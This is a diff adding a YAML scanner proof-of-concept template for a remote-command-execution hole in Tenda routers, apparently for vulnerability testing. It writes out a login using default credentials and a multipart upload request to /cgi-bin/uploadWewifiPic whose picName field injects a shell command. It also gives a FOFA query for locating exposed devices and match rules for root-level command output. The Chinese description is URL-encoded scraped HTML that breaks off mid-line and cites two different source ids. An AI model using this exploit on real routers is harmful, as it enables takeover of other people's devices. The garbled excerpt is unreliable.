@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-6956'
+Name: 'T8-1Tenda-路由器-RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/login/Auth'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+    PostData: |-
+      username=admin&password=Z3Vlc3Q%3D
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/cgi-bin/uploadWewifiPic'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryEHyn0rb3RDhDg11R
+      Cookie: user=admin
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+    PostData: |-
+      ------WebKitFormBoundaryEHyn0rb3RDhDg11R
+      Content-Disposition: form-data; name="picName"
+      wewifipic1`ls>/webroot/1.txt`
+      ------WebKitFormBoundaryEHyn0rb3RDhDg11R
+      Content-Disposition: form-data; name="uploadFile"; filename="1.png"
+      Content-Type: image/png
+      1
+      ------WebKitFormBoundaryEHyn0rb3RDhDg11R--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】T8-1Tenda-路由器-RCE
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ET8-1Tenda-路由器-RCE%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E腾达路由器后台 uploadWewifiPic 路由存在%3Ca href="https://so.csdn.net/so/search?q=%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E&spm=1001.2101.3001.7020"%3E命令执行漏洞%3C/a%3E，攻击者可利用漏洞执行任意命令获取服务器权限。%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972535509602.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3EFOFA：app="Tenda-路由器"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3E默认弱口令登录%3C!-- raw HTML omitted --%3E账号：admin 密码：guest、admin等（base64编码）也可以登录页面直接尝试%3C!-- raw HTML omitted --%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /login/Auth HTTP/1.1
+  Host: your-ip
+  Content-Type: application/x-www-form-urlencoded
+  Accept-Encoding: gzip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Length: 34
+  username=admin&password=Z3Vlc3Q%3D
+  %3C/pre%3E
+  %3Cp%3E效果图:%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972536583063.png" alt="image"%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /login/Auth HTTP/1.1
+  Host: your-i
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-17492）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117492
+  https://so.csdn.net/so/search?q=%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E&spm=1001.2101.3001.7020
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725972535509602.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: T8-1Tenda-路由器-RCE
+    Description: |
+      【语料描述】T8-1Tenda-路由器-RCE
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ET8-1Tenda-路由器-RCE%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E腾达路由器后台 uploadWewifiPic 路由存在%3Ca href="https://so.csdn.net/so/search?q=%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E&spm=1001.2101.3001.7020"%3E命令执行漏洞%3C/a%3E，攻击者可利用漏洞执行任意命令获取服务器权限。%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972535509602.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3EFOFA：app="Tenda-路由器"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3E默认弱口令登录%3C!-- raw HTML omitted --%3E账号：admin 密码：guest、admin等（base64编码）也可以登录页面直接尝试%3C!-- raw HTML omitted --%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /login/Auth HTTP/1.1
+      Host: your-ip
+      Content-Type: application/x-www-form-urlencoded
+      Accept-Encoding: gzip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Length: 34
+      username=admin&password=Z3Vlc3Q%3D
+      %3C/pre%3E
+      %3Cp%3E效果图:%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972536583063.png" alt="image"%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /login/Auth HTTP/1.1
+      Host: your-i
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-17492）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-17492)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-17492). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
